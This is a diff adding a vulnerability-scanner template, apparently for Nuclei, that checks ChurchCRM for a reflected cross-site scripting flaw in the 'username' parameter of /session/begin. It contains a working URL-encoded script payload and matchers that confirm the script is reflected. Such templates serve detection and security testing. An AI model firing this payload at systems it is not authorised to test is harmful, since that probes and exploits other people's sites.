@@ -1,0 +1,31 @@
+id: churchcrm-xss
+name: ChurchCRM - Cross-Site Scripting
+author: pikpikcu
+severity: medium
+description: A reflected cross-site scripting (XSS) vulnerability was discovered in ChurchCRM via the 'username' parameter in /session/begin.
+tags:
+- churchcrm
+- xss
+- crm
+- vuln
+- nuclei
+references:
+- https://github.com/ChurchCRM/CRM/blob/91cfa8eb00aef724705f5e038c236c146c6cf3a6/src/session/templates/begin-session.php#L39
+info:
+  cwe-id: CWE-80
+  cvss-score: 6.5
+  cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:L/I:L/A:N
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /session/begin?username=%22%3E%3Cscript%3Ealert(document.domain)%3C/script%3E
+  redirects: false
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    condition: and
+    dsl:
+    - status_code == 200
+    - contains(to_lower(content_type), "text/html")
+    - contains_all(tolower(body), "<script>alert(document.domain)</script>", "churchcrm")
